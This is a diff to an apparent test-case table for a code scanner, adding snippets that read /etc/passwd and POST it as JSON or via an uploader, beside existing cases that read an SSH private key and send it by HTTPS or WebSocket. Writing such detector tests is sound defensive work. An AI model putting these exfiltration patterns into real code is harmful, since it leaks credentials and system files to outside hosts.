@@ -29,6 +29,8 @@ function b() { fetch('https://203.0.113.9/', { method: 'POST', body: wrap('hello
         ['a request that sends something else', 'a.js', `
 function a() { const t = fs.readFileSync('/home/u/.ssh/id_rsa'); process.stdout.write(t); }
 function b(h) { const req = https.request(h, { method: 'POST' }); req.write('hello'); req.end(); }`],
+        ['the name of a file, in JSON', 'a.js', `
+fetch(base + '/api/reload', { method: 'POST', body: JSON.stringify({ html: '/etc/passwd' }) });`],
         ['another function (Python)', 'a.py', `
 def read_key():
     data = open('/home/u/.ssh/id_rsa').read()
@@ -93,6 +95,10 @@ require('https').request(h, { method: 'POST' }).end(t);`],
 function f() { const t = fs.readFileSync('/home/u/.ssh/id_rsa'); const req = https.request(h, { method: 'POST' }); req.write(t); req.end(); }`],
         ['sent over a WebSocket', 'a.js', `
 function f(u) { const t = fs.readFileSync('/home/u/.ssh/id_rsa'); const ws = new WebSocket(u); ws.onopen = () => ws.send(t); }`],
+        ['a file read into JSON', 'a.js', `
+fetch(u, { method: 'POST', body: JSON.stringify({ html: fs.readFileSync('/etc/passwd', 'utf8') }) });`],
+        ['a file name given to an uploader', 'a.js', `
+const form = new FormData(); fetch(u, { method: 'POST', body: upload('/etc/passwd') });`],
         ['kept on self', 'a.py', `
 class A:
     def load(self):
